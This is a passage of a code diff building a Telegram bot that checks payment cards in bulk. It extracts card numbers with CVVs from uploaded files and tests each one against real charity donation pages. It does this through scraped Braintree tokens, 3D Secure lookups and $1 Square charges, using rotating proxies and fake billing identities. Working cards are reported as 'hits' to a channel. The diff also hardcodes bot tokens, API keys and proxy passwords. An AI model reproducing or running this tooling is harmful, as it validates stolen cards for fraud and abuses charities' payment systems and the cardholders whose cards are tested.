@@ -1,14 +1,35 @@
 #!/usr/bin/env python3
 # ============================================================
-#  test_square.py — Square Checker (working version, tested)
+#  main.py — GiveWP Square + Braintree 3DS Checker (v3 Final)
 # ============================================================
 
-import asyncio
+import telebot
+from telebot.async_telebot import AsyncTeleBot
+from telebot import types
 import os
 import re
 import sys
 import time
+import random
+import string
+import asyncio
+import httpx
 import json
+import base64
+from urllib.parse import urlparse
+from fake_useragent import UserAgent
+from datetime import datetime
+from faker import Faker
+
+from telethon import TelegramClient, functions, types as tl_types
+from telethon.sessions import StringSession
+from telethon.errors import (
+    InviteRequestSentError, ChannelPrivateError, FloodWaitError,
+    UsernameNotOccupiedError, UsernameInvalidError, ChatAdminRequiredError,
+    AuthKeyUnregisteredError, RPCError,
+)
+from telethon.tl.functions.channels import JoinChannelRequest
+from telethon.tl.functions.messages import ImportChatInviteRequest, CheckChatInviteRequest
 
 try:
     from playwright.async_api import async_playwright
@@ -17,54 +38,476 @@ except ImportError:
     async_playwright = None
     HAS_PLAYWRIGHT = False
 
-sys.stdout.reconfigure(line_buffering=True)
+fake = Faker()
 
-SQUARE_URL = "https://www.andrewscenter.com/donate/"
+# ═══════════════════ Telethon API ═══════════════════
+TG_API_ID = 38931013
+TG_API_HASH = "706997d42dd0e79e3d12debc1816001b"
+TG_SESSION_FILE = "session.txt"
 
-PROXIES = [
+# ==================== Braintree Config ====================
+SITE_URL = "https://cllsupport.org.uk"
+DONATE_URL = f"{SITE_URL}/donate/"
+BRAINTREE_GRAPHQL = "https://payments.braintree-api.com/graphql"
+BRAINTREE_API = "https://api.braintreegateway.com"
+
+STATUS_MAP = {
+    "authenticate_successful": "PASSED",
+    "authenticate_attempt_successful": "PASSED",
+    "challenge_required": "OTP_REQUIRED",
+    "authenticate_frictionless_failed": "OTP_REQUIRED",
+    "lookup_card_error": "NOT_ENROLLED",
+    "authenticate_rejected": "NOT_ENROLLED",
+    "lookup_error": "ERROR",
+    "authenticate_unavailable": "NOT_ENROLLED",
+    "authenticate_error": "ERROR",
+    "no_response": "FAILED",
+}
+STATUS_EMOJI = {"PASSED": "✅", "OTP_REQUIRED": "🔐", "NOT_ENROLLED": "⚠️",
+                "DECLINED": "🚫", "FAILED": "❌", "ERROR": "❌"}
+
+# ==================== Square Config ====================
+SQUARE_DEFAULT_URL = "https://www.andrewscenter.com/donate/"
+
+# ==================== Settings ====================
+TOKEN = '8840828420:AAEzYToODDQIt-gSl89FmaDNhytOH9t4W6M'
+ADMINS = [6843321125]
+VIP_USERS = {}
+ALL_USERS = set()
+stop_users = {}
+last_check_time = {}
+ANTI_SPAM_SECONDS = 7
+CODES = {}
+pending_files = {}
+hit_counter = 0
+HIT_CHAT_ID = -1002429830194
+VIP_FILE_LIMIT = 2000
+SPLIT_MIN_PER_PART = 300
+
+SCR_LIMITS = {"free": 10000, "vip": 50000, "admin": 100000}
+BIN_CACHE = {}
+SQUARE_PW_LOCK = asyncio.Lock()
+SQUARE_URL_FILE = "square_url.txt"
+
+# ---- Proxies للـ Square ----
+SQUARE_PROXIES = [
     "175.29.135.7:5433:5K05CT880J2D:VE1MSDRGFDZB",
     "175.29.133.8:5433:799JRELTBPAE:F7BQ7D3EQSQA",
     "ca.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
     "34.43.46.91:443:kdkayekb:4jfl88kr05ci",
     "103.204.108.142:12345:naveed:Qwerty_123ABC",
 ]
+_sq_proxy_cycle = 0
+_sq_dead_proxies = set()
 
-def parse_proxy(s):
+bot = AsyncTeleBot(TOKEN, parse_mode="HTML")
+
+def kb(rows):
+    return json.dumps({"inline_keyboard": rows})
+
+# ==================== Telethon ====================
+tg_client = None
+tg_lock = asyncio.Lock()
+
+def _load_session():
+    if os.path.exists(TG_SESSION_FILE):
+        try:
+            with open(TG_SESSION_FILE, "r") as f:
+                return f.read().strip()
+        except Exception:
+            return None
+    return None
+
+async def init_telethon():
+    global tg_client
+    if not TG_API_ID or not TG_API_HASH: return False
+    s = _load_session()
+    if not s: return False
+    try:
+        try: StringSession(s)
+        except Exception: return False
+        tg_client = TelegramClient(StringSession(s), TG_API_ID, TG_API_HASH)
+        await tg_client.connect()
+        if not await tg_client.is_user_authorized():
+            await tg_client.disconnect()
+            tg_client = None
+            return False
+        return True
+    except Exception:
+        tg_client = None
+        return False
+
+async def reload_telethon(new_session):
+    global tg_client
+    async with tg_lock:
+        if tg_client:
+            try: await tg_client.disconnect()
+            except Exception: pass
+            tg_client = None
+        with open(TG_SESSION_FILE, "w") as f:
+            f.write(new_session)
+        return await init_telethon()
+
+# ==================== Card Regex ====================
+CARD_REGEX = re.compile(
+    r'(?<!\d)(\d{12,19})\s*[|:/\s]\s*(\d{1,2})\s*[|:/\s]\s*(\d{2,4})\s*[|:/\s]\s*(\d{3,4})(?!\d)'
+)
+
+def normalize_card(card):
+    parts = card.split("|")
+    if len(parts) < 4: return None
+    try:
+        num, mm, yy, cvv = parts[0].strip(), parts[1].strip(), parts[2].strip(), parts[3].strip()
+        if len(num) < 12 or len(num) > 19 or not num.isdigit(): return None
+        m = int(mm)
+        if m < 1 or m > 12: return None
+        if len(yy) == 2: yy = "20" + yy
+        if len(yy) != 4: return None
+        y = int(yy)
+        if y < 2000 or y > 2099: return None
+        if len(cvv) < 3 or len(cvv) > 4 or not cvv.isdigit(): return None
+        return f"{num}|{m:02d}|{yy}|{cvv}"
+    except Exception:
+        return None
+
+def is_expired(card):
+    try:
+        p = card.split("|")
+        m = int(p[1]); y = int(p[2])
+        now = datetime.now()
+        return y < now.year or (y == now.year and m < now.month)
+    except Exception:
+        return True
+
+def extract_cards_from_text(text):
+    out = []
+    for m in CARD_REGEX.finditer(text):
+        n, mm, yy, cvv = m.groups()
+        c = normalize_card(f"{n}|{mm}|{yy}|{cvv}")
+        if c: out.append(c)
+    return out
+
+# ==================== BIN ====================
+async def get_bin_info(bin_number):
+    if bin_number in BIN_CACHE: return BIN_CACHE[bin_number]
+    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
+        try:
+            async with httpx.AsyncClient(timeout=10) as client:
+                r = await client.get(url)
+            if r.status_code != 200: continue
+            data = r.json()
+            brand = data.get("scheme") or data.get("brand") or data.get("type")
+            card_type = data.get("type") or data.get("card_type")
+            bank = data.get("bank", {}).get("name") if isinstance(data.get("bank"), dict) else data.get("bank")
+            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
+            if not bank: bank = data.get("issuer") or data.get("bank_name")
+            if not country: country = data.get("country_name")
+            if brand or bank or country:
+                result = (f"{brand or 'Unknown'} - {card_type or 'Unknown'}", bank or "Unknown", country or "Unknown")
+                BIN_CACHE[bin_number] = result
+                return result
+        except Exception:
+            continue
+        await asyncio.sleep(0.3)
+    return "Unknown", "Unknown", "Unknown"
+
+async def get_country_code(bin_number):
+    if bin_number in BIN_CACHE:
+        return BIN_CACHE[bin_number][2]
+    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
+        try:
+            async with httpx.AsyncClient(timeout=10) as client:
+                r = await client.get(url)
+            if r.status_code != 200: continue
+            data = r.json()
+            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
+            if not country: country = data.get("country_name")
+            if country: return country
+        except Exception:
+            continue
+        await asyncio.sleep(0.3)
+    return "Unknown"
+
+# ==================== Premium Emoji ====================
+PREMIUM_EMOJI_IDS = {
+    "⚡": "6037229996622225123", "📌": "6037597564218384009", "🤖": "6039619012051082706",
+    "🔥": "5206607081334906820", "💳": "5445353829304387411", "💵": "5197434882321567830",
+    "❌": "6039615816595414817", "⏱": "5382194935057372936", "🏦": "5332455502917949981",
+    "🌐": "5447410659077661506", "👤": "6041709716231429926", "🛡": "5197288647275071607",
+    "👑": "5256143829672672750", "🔗": "5933844889652432294", "📊": "5231200819986047254",
+    "🚀": "5195033767969839232", "💎": "5352836170709474118", "✅": "6034891730526935918",
+    "👥": "6046639187636003094", "🦾": "6042051651462766312", "🌟": "5956369596528204273",
+    "💰": "6125337376639161874", "🎉": "6039789659691688114", "🔈": "5388632425314140043",
+    "😂": "5352615886131831104", "⭐": "6034999602925542852", "🎺": "5929509352095354418",
+    "👁": "5976794472418121581", "💀": "5976323628038363401", "🛑": "5260293700088511294",
+    "🧹": "5260293700088511294", "📁": "5260293700088511294", "🔧": "6026056450223116307",
+    "📤": "6026056450223116307", "📥": "6026056450223116307", "😱": "5222466772061436244",
+    "🎁": "6026316531967726726", "⏸": "6026056450223116307", "💸": "5231449120635370684",
+    "🛍": "5229064374403998351", "🔜": "5440621591387980068", "⏹": "5359543311897998264",
+    "ADMIN": "6125216237086579378", "GATE": "5929335569128623821", "BOT": "6039619012051082706",
+    "VIP": "6039601162167000043", "TOOLS": "6026056450223116307",
+    "⛔": "6041670868252237690", "⏺": "6026056450223116307", "😬": "6125216237086579378",
+    "💸️": "6122682287986317242",
+    "📋": "5978964719392787593",
+    "🧪": "5967643103996158855",
+    "⚠️": "5420323339723881652"
+}
+
+def premium_emoji(text):
+    if not text: return text
+    result = text
+    for emoji in sorted(PREMIUM_EMOJI_IDS.keys(), key=len, reverse=True):
+        if emoji in result:
+            result = result.replace(emoji, f'<tg-emoji emoji-id="{PREMIUM_EMOJI_IDS[emoji]}">{emoji}</tg-emoji>')
+    return result
+
+def get_user_status(user_id):
+    if user_id in ADMINS: return "Admin 👑"
+    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time(): return "Premium 💎"
+    return "Free User 🤖"
+
+def get_scr_limit(user_id):
+    if user_id in ADMINS: return SCR_LIMITS["admin"]
+    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time(): return SCR_LIMITS["vip"]
+    return SCR_LIMITS["free"]
+
+# ==================== Ban ====================
+BLOCK_FILE = "blockusers.txt"
+def load_blocked():
+    if not os.path.exists(BLOCK_FILE):
+        open(BLOCK_FILE, "w").close(); return set()
+    with open(BLOCK_FILE, "r") as f:
+        return set(l.strip() for l in f if l.strip())
+def save_blocked(s):
+    with open(BLOCK_FILE, "w") as f:
+        for uid in s: f.write(f"{uid}\n")
+def is_banned(uid): return str(uid) in load_blocked()
+def add_ban(uid):
+    s = load_blocked(); s.add(str(uid)); save_blocked(s)
+def remove_ban(uid):
+    s = load_blocked(); s.discard(str(uid)); save_blocked(s)
+
+BAN_REPLY_TEXT = "لقد تم حظرك، يرجى التواصل مع الأدمن لفكه"
+
+def banned_guard(message):
+    if is_banned(message.from_user.id):
+        try:
+            asyncio.create_task(bot.reply_to(message, BAN_REPLY_TEXT))
+        except Exception:
+            pass
+        return True
+    return False
+
+# ==================== Braintree ====================
+def bt_lookup_bin(bin_num):
+    try:
+        r = httpx.get(
+            f"https://lookup.binlist.net/{bin_num}",
+            headers={'Accept-Version': '3', 'User-Agent': 'Mozilla/5.0'},
+            timeout=5
+        )
+        data = r.json()
+        scheme = data.get('scheme', 'UNKNOWN').upper()
+        card_type = data.get('type', 'UNKNOWN').upper()
+        bank = data.get('bank', {}).get('name', 'GENERIC').upper()
+        country_code = data.get('country', {}).get('alpha2', 'XX').upper()
+        prepaid = data.get('prepaid', False)
+        return f"{scheme} {card_type} - {bank} ({country_code})" + (" | PREPAID" if prepaid else "")
+    except Exception:
+        return "UNKNOWN BIN"
+
+def bt_detect_brand(cc):
+    if cc.startswith("4"): return "VISA"
+    if cc.startswith("5"): return "MASTERCARD"
+    if cc.startswith("3"): return "AMEX"
+    return "DISCOVER"
+
+class BraintreeChecker:
+    def __init__(self):
+        self.session = httpx.Client(timeout=30, headers={
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/148.0.0.0 Safari/537.36",
+            "Accept": "text/html,application/xhtml+xml",
+            "Accept-Language": "en-GB,en;q=0.9",
+        })
+        self.auth = None
+        self.merch = None
+        self.last_refresh = 0
+
+    def refresh(self, force=False):
+        now = time.time()
+        if not force and self.auth and self.merch and (now - self.last_refresh) < 300:
+            return True
+        try:
+            r = self.session.get(DONATE_URL, timeout=20)
+            m = re.search(r'name="clientToken"\s+value="([^"]+)"', r.text)
+            if not m:
+                m = re.search(r'var\s+wc_braintree_client_token\s*=\s*\["(.*?)"\]', r.text)
+            if m:
+                token_b64 = m.group(1)
+                decoded = base64.b64decode(token_b64).decode("utf-8")
+                data = json.loads(decoded)
+                auth = data.get("authorizationFingerprint", "")
+                merch = data.get("merchantId", "")
+                if auth and merch:
+                    self.auth = auth
+                    self.merch = merch
+                    self.last_refresh = now
+                    return True
+        except Exception:
+            pass
+        return False
+
+    def tokenize_card(self, cc, mm, yy, cvv):
+        if len(yy) == 2: yy = "20" + yy
+        query = """mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) {
+            tokenizeCreditCard(input: $input) { token creditCard { bin brandCode last4 } }
+        }"""
+        variables = {"input": {"creditCard": {"number": cc, "expirationMonth": mm,
+                     "expirationYear": yy, "cvv": cvv}, "options": {"validate": False}}}
+        headers = {"User-Agent": fake.user_agent(), "Accept": "application/json",
+                   "Authorization": f"Bearer {self.auth}", "Braintree-Version": "2018-05-10",
+                   "Content-Type": "application/json"}
+        body = {"clientSdkMetadata": {"source": "client", "integration": "custom",
+                "sessionId": str(fake.uuid4())}, "query": query, "variables": variables,
+                "operationName": "TokenizeCreditCard"}
+        try:
+            resp = self.session.post(BRAINTREE_GRAPHQL, headers=headers, json=body, timeout=30)
+            data = resp.json()
+            if "errors" in data:
+                return None, None, None, data["errors"][0].get("message", "Unknown")
+            token = data["data"]["tokenizeCreditCard"]["token"]
+            ci = data["data"]["tokenizeCreditCard"]["creditCard"]
+            return token, ci.get("last4", ""), ci.get("brandCode", "VISA"), None
+        except Exception as e:
+            return None, None, None, str(e)[:80]
+
+    def lookup_3ds(self, token, cc):
+        url = f"{BRAINTREE_API}/merchants/{self.merch}/client_api/v1/payment_methods/{token}/three_d_secure/lookup"
+        payload = {
+            "amount": "1.00", "browserColorDepth": 24, "browserJavaEnabled": False,
+            "browserJavascriptEnabled": True, "browserLanguage": "en-GB",
+            "browserScreenHeight": 800, "browserScreenWidth": 360,
+            "browserTimeZone": -345, "deviceChannel": "Browser",
+            "additionalInfo": {"ipAddress": fake.ipv4(), "billingLine1": "New York",
+                "billingCity": "New York", "billingState": "NY", "billingPostalCode": "10080",
+                "billingCountryCode": "US", "billingPhoneNumber": "998773772",
+                "billingGivenName": "John", "billingSurname": "Doe",
+                "email": f"john{random.randint(100, 999)}@gmail.com"},
+            "bin": cc[:6], "dfReferenceId": f"0_{fake.uuid4()}",
+            "clientMetadata": {"requestedThreeDSecureVersion": "2", "sdkVersion": "web/3.115.1",
+                "cardinalDeviceDataCollectionTimeElapsed": random.randint(400, 2000),
+                "issuerDeviceDataCollectionTimeElapsed": random.randint(800, 5000),
+                "issuerDeviceDataCollectionResult": True},
+            "authorizationFingerprint": self.auth,
+            "braintreeLibraryVersion": "braintree/web/3.115.1",
+            "_meta": {"merchantAppId": "cllsupport.org.uk", "platform": "web",
+                "sdkVersion": "3.115.1", "source": "client", "integration": "custom",
+                "integrationType": "custom", "sessionId": str(fake.uuid4())},
+        }
+        try:
+            resp = self.session.post(url, headers={"User-Agent": fake.user_agent(),
+                "Accept": "application/json", "Content-Type": "application/json"},
+                json=payload, timeout=45)
+            if resp.status_code in [200, 201] and resp.text.strip():
+                return resp.json()
+        except Exception:
+            pass
+        return {}
+
+    def parse_status(self, lookup):
+        try: return lookup["paymentMethod"]["threeDSecureInfo"]["status"]
+        except Exception:
+            ls = json.dumps(lookup)
+            for code in STATUS_MAP:
+                if code in ls: return code
+        return "no_response"
+
+    def get_enrolled(self, lookup, result_code):
+        try:
+            e = lookup["paymentMethod"]["threeDSecureInfo"]["enrolled"]
+            return {"Y": "ENROLLED", "N": "NOT_ENROLLED", "U": "UNKNOWN"}.get(e, "UNKNOWN")
+        except Exception:
+            pass
+        emap = {"authenticate_successful": "ENROLLED", "authenticate_attempt_successful": "ENROLLED",
+                "challenge_required": "ENROLLED", "authenticate_frictionless_failed": "ENROLLED",
+                "lookup_card_error": "NOT_ENROLLED", "authenticate_rejected": "NOT_ENROLLED",
+                "lookup_error": "NOT_ENROLLED", "authenticate_unavailable": "NOT_ENROLLED",
+                "authenticate_error": "NOT_ENROLLED", "no_response": "UNKNOWN"}
+        return emap.get(result_code, "UNKNOWN")
+
+    def check_card(self, card_input):
+        parts = card_input.strip().replace('/', '|').split('|')
+        if len(parts) < 4:
+            return {'status': 'ERROR', 'message': 'INVALID_FORMAT', 'brand': 'UNKNOWN',
+                    'last4': '0000', 'enrolled': 'N/A', 'time': 0}
+        cc, mm, yy, cvv = parts[0].strip(), parts[1].strip().zfill(2), parts[2].strip(), parts[3].strip()
+        t0 = time.time()
+        if not self.auth or not self.merch: self.refresh(force=True)
+        token, last4, brand, err = self.tokenize_card(cc, mm, yy, cvv)
+        if not token and self.refresh(force=True):
+            token, last4, brand, err = self.tokenize_card(cc, mm, yy, cvv)
+        if not token:
+            return {'status': 'FAILED', 'message': err or 'TOKEN_FAILED',
+                    'brand': bt_detect_brand(cc), 'last4': cc[-4:], 'enrolled': 'N/A',
+                    'time': time.time() - t0}
+        lookup = self.lookup_3ds(token, cc)
+        rc = self.parse_status(lookup)
+        return {'status': STATUS_MAP.get(rc, "UNKNOWN"), 'message': rc,
+                'brand': brand, 'last4': last4, 'enrolled': self.get_enrolled(lookup, rc),
+                'time': time.time() - t0}
+
+bt_checker = BraintreeChecker()
+
+# ==================== Square (GiveWP) ====================
+def _load_square_url():
+    if os.path.exists(SQUARE_URL_FILE):
+        try:
+            with open(SQUARE_URL_FILE) as f:
+                u = f.read().strip()
+            return u or SQUARE_DEFAULT_URL
+        except Exception:
+            return SQUARE_DEFAULT_URL
+    return SQUARE_DEFAULT_URL
+
+def _save_square_url(url):
+    with open(SQUARE_URL_FILE, "w") as f:
+        f.write(url)
+
+def _sq_parse_proxy(s):
     p = s.split(":")
     if len(p) == 4:
         return {"host": p[0], "port": p[1], "user": p[2], "pass": p[3]}
     return None
 
-_proxy_cycle = 0
-_dead_proxies = set()
-
-def get_next_proxy():
-    global _proxy_cycle
-    if not PROXIES:
+def _sq_get_next_proxy():
+    global _sq_proxy_cycle
+    if not SQUARE_PROXIES:
         return None
-    if len(_dead_proxies) >= len(PROXIES):
-        _dead_proxies.clear()
+    if len(_sq_dead_proxies) >= len(SQUARE_PROXIES):
+        _sq_dead_proxies.clear()
     while True:
-        proxy_str = PROXIES[_proxy_cycle % len(PROXIES)]
-        _proxy_cycle += 1
-        if proxy_str in _dead_proxies:
+        proxy_str = SQUARE_PROXIES[_sq_proxy_cycle % len(SQUARE_PROXIES)]
+        _sq_proxy_cycle += 1
+        if proxy_str in _sq_dead_proxies:
             continue
-        return parse_proxy(proxy_str)
+        return _sq_parse_proxy(proxy_str)
 
-def mark_proxy_dead(proxy_str):
+def _sq_mark_proxy_dead(proxy_str):
     if proxy_str:
-        _dead_proxies.add(proxy_str)
-
+        _sq_dead_proxies.add(proxy_str)
 
 class GiveWPSquareChecker:
-    def __init__(self, target_url, timeout=180, headless=True, proxy=None, debug=False):
+    def __init__(self, target_url, timeout=180, headless=True, debug=False, proxy=None):
         self.target_url = target_url
         self.timeout = timeout
         self.headless = headless
-        self.proxy = proxy
         self.debug = debug
+        self.proxy = proxy
         self.ua = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                    "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
+
+    def _log(self, msg):
+        if self.debug: print(f"[SQ] {msg}", flush=True)
 
     async def _submit_async(self, card_number, exp_month, exp_year, cvv,
                              email="wafabro657@gmail.com", first_name="Brop", last_name="Wafa",
@@ -152,9 +595,9 @@ class GiveWPSquareChecker:
                 await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
                 await ctx.clear_cookies()
-                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=60_000)
+                await page.goto(self.target_url, wait_until="domcontentloaded", timeout=self.timeout * 1000)
                 await page.wait_for_timeout(5000)
-                await page.reload(wait_until="domcontentloaded", timeout=60_000)
+                await page.reload(wait_until="domcontentloaded", timeout=self.timeout * 1000)
                 await page.wait_for_timeout(5000)
 
                 give_frame = None
@@ -239,7 +682,6 @@ class GiveWPSquareChecker:
                             await loc.fill(""); await loc.type(val, delay=30)
                     except Exception: pass
                 await give_frame.wait_for_timeout(1500)
-
                 for sel in ['button[type="submit"]:has-text("Continue")',
                             'button:has-text("Continue")', 'button[type="submit"]']:
                     try:
@@ -424,46 +866,1098 @@ class GiveWPSquareChecker:
         result["elapsed"] = round(time.time() - t0, 2)
         return result
 
+square_semaphore = asyncio.Semaphore(2)
 
-async def check_square_card_with_retry(card_full, retries=3):
-    last_result = None
-    for attempt in range(retries):
-        proxy = get_next_proxy()
-        print(f"\n[Attempt {attempt+1}/{retries}] Proxy: {proxy['host'] if proxy else 'none'}", flush=True)
-        try:
-            gw = GiveWPSquareChecker(SQUARE_URL, headless=True, proxy=proxy)
-            result = await gw.check_card(card_full)
-            last_result = result
+async def check_square_card(card_full):
+    async with square_semaphore:
+        url = _load_square_url()
+        last_result = None
+        for attempt in range(3):
+            proxy = _sq_get_next_proxy()
+            try:
+                gw = GiveWPSquareChecker(url, debug=False, headless=True, proxy=proxy)
+                result = await gw.check_card(card_full)
+                last_result = result
+                status = result.get("status", "ERROR")
+                msg = result.get("message", "")
+                if status == "ERROR" and any(k in msg.lower() for k in [
+                    "proxy", "timeout", "timed out", "connection", "econnrefused", "net::err"
+                ]):
+                    if proxy:
+                        _sq_mark_proxy_dead(f"{proxy['host']}:{proxy['port']}:{proxy['user']}:{proxy['pass']}")
+                    continue
+                return result
+            except Exception as e:
+                last_result = {"ok": False, "status": "ERROR", "message": str(e)[:150],
+                               "card": card_full, "elapsed": 0}
+                continue
+        return last_result or {"ok": False, "status": "ERROR", "message": "all attempts failed",
+                               "card": card_full, "elapsed": 0}
+
+# ==================== Hit Sender ====================
+async def send_hit(chat_id, hc, username, status_text, response, gateway_name):
+    txt = f"""⚡ 𝗵𝗶𝘁 𝗗𝗲𝘁𝗲𝗰𝘁𝗲𝗱 #{hc} 📌
+- - - - - - - - - - - - - - - - - - - - - -
+⚡ 𝐔𝐬𝐞𝐫: @{username}
+⚡ 𝐒𝐭𝐚𝐭𝐮𝐬: {status_text}
+⚡ 𝐑𝐞𝐬𝐩𝐨𝐧𝐬𝐞: <code>{response}</code>
+⚡ 𝐆𝐚𝐭𝐞𝐰𝐚𝐲: {gateway_name}
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1"""
+    try: await bot.send_message(HIT_CHAT_ID, premium_emoji(txt))
+    except Exception: pass
+
+# ==================== Formatters ====================
+async def format_braintree_response(card_full, result_dict, taken, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    status = result_dict.get('status', 'ERROR')
+    message = result_dict.get('message', '')
+    mapping = {'authenticate_successful': ('Passed', '✅'),
+               'authenticate_attempt_successful': ('Passed (Attempt)', '✅'),
+               'challenge_required': ('OTP', '🔐'),
+               'authenticate_frictionless_failed': ('Failed', '⚠️'),
+               'authenticate_rejected': ('Not Enrolled', '⚠️'),
+               'lookup_card_error': ('Not Enrolled', '⚠️')}
+    if message in mapping: ds, se = mapping[message]
+    elif status == 'ERROR': ds, se = 'Error', '❌'
+    else: ds, se = message or 'Unknown', '❓'
+    return premium_emoji(f"""💳 #brantree_3ds [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+📋 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{message}</code>
+{se} 𝗦𝘁𝗮𝘁𝘂𝘀 : {ds}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status})
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
+async def format_square_response(card_full, result, taken, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    status = result.get("status", "ERROR")
+    message = result.get("message", "")
+    if status == "CHARGE": se, st = "🔥", "Charge $1"
+    elif status == "LIVE": se, st = "💵", "Live (Insufficient)"
+    elif status == "DECLINED": se, st = "❌", "Declined"
+    else: se, st = "⚠️", "Error"
+    return premium_emoji(f"""💳 #Square_1$ [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+📋 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{message}</code>
+{se} 𝗦𝘁𝗮𝘁𝘂𝘀 : {st}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status})
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
+# ==================== File Processors ====================
+async def process_braintree_file(file_path, chat_id, gateway_name="Braintree 3DS", username="Unknown"):
+    user_id = chat_id
+    stop_users[user_id] = False
+    try:
+        pc = oc = dc = nc = fc = ec = 0
+        counter = 0
+        approved_cards = []
+        panel_msg = await bot.send_message(chat_id, premium_emoji("💳 Braintree 3DS Checking..."))
+        loop = asyncio.get_event_loop()
+        with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
+            lines = f.readlines()
+        valid_cards = []
+        for line in lines:
+            valid_cards.extend(extract_cards_from_text(line))
+        total = len(valid_cards)
+        if total == 0:
+            await bot.send_message(chat_id, premium_emoji("❌ No valid cards found."))
+            return
+        us = get_user_status(user_id)
+        for card_full in valid_cards:
+            if stop_users.get(user_id):
+                await bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
+                break
+            counter += 1
+            t0 = time.time()
+            rd = await loop.run_in_executor(None, bt_checker.check_card, card_full)
+            taken = round(time.time() - t0, 2)
+            status = rd.get('status', 'ERROR')
+            msg = rd.get('message', '')
+            enr = rd.get('enrolled', 'N/A')
+            if status == 'PASSED':
+                pc += 1
+                approved_cards.append(f"{card_full} | PASSED | {msg} | Enrolled: {enr}")
+                await bot.send_message(chat_id, await format_braintree_response(card_full, rd, taken, username, us, "Mass"))
+            elif status == 'OTP_REQUIRED':
+                oc += 1
+                approved_cards.append(f"{card_full} | OTP_REQUIRED | {msg} | Enrolled: {enr}")
+                await bot.send_message(chat_id, await format_braintree_response(card_full, rd, taken, username, us, "Mass"))
+            elif status == 'DECLINED': dc += 1
+            elif status == 'NOT_ENROLLED': nc += 1
+            elif status == 'FAILED': fc += 1
+            else: ec += 1
+            markup = kb([[{"text": "🛑 STOP", "callback_data": f"stop_mass_{user_id}"}]])
+            emoji = STATUS_EMOJI.get(status, '❓')
+            panel = f"""⚡ {gateway_name}
+⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
+{emoji} 𝐑𝐞𝐬𝐮𝐥𝐭: <code>{status}: {msg[:60]}</code>
+- - - - - - - - - - - - - - - -
+✅ 𝐀𝐩𝐩𝐫𝐨𝐯𝐞𝐝: <code>{pc + oc}</code>
+🚫 𝐃𝐞𝐜𝐥𝐢𝐧𝐞𝐝: <code>{dc}</code>
+⚠️ 𝐍𝐨𝐭 𝐄𝐧𝐫𝐨𝐥𝐥𝐞𝐝: <code>{nc}</code>
+- - - - - - - - - - - - - - - -
+💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
+- - - - - - - - - - - - - - - -
+📊 𝐓𝐨𝐭𝐚𝐥: <code>{counter}/{total}</code>"""
+            try:
+                await bot.edit_message_text(premium_emoji(panel), chat_id, panel_msg.message_id, reply_markup=markup)
+            except Exception: pass
+            await asyncio.sleep(1)
+        await bot.send_message(chat_id, premium_emoji(f"🚀 {gateway_name} complete!\n📊 Total: {counter}\n✅ Approved: {pc + oc} (PASSED: {pc} | OTP: {oc})\n🚫 Declined: {dc}\n⚠️ Not Enrolled: {nc}"))
+        if approved_cards:
+            af = f"approved_{user_id}_{int(time.time())}.txt"
+            with open(af, 'w', encoding='utf-8') as f:
+                f.write("\n".join(approved_cards))
+            with open(af, 'rb') as f:
+                await bot.send_document(chat_id, f, caption=premium_emoji(f"✅ 𝐀𝐏𝐏𝐑𝐎𝐕𝐄𝐃 𝐂𝐚𝐫𝐝𝐬\n📊 Total: <code>{len(approved_cards)}</code>\n🔐 OTP: {oc} | ✅ PASSED: {pc}"))
+            os.remove(af)
+        try: os.remove(file_path)
+        except Exception: pass
+    except Exception as e:
+        await bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
+
+async def process_square_file(file_path, chat_id, gateway_name="Square 1$", username="Unknown"):
+    global hit_counter
+    if not HAS_PLAYWRIGHT:
+        await bot.send_message(chat_id, premium_emoji("❌ Playwright not installed on the server."))
+        return
+    user_id = chat_id
+    stop_users[user_id] = False
+    try:
+        charge = live = declined = errors = 0
+        counter = 0
+        with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
+            lines = f.readlines()
+        valid_cards = []
+        for line in lines:
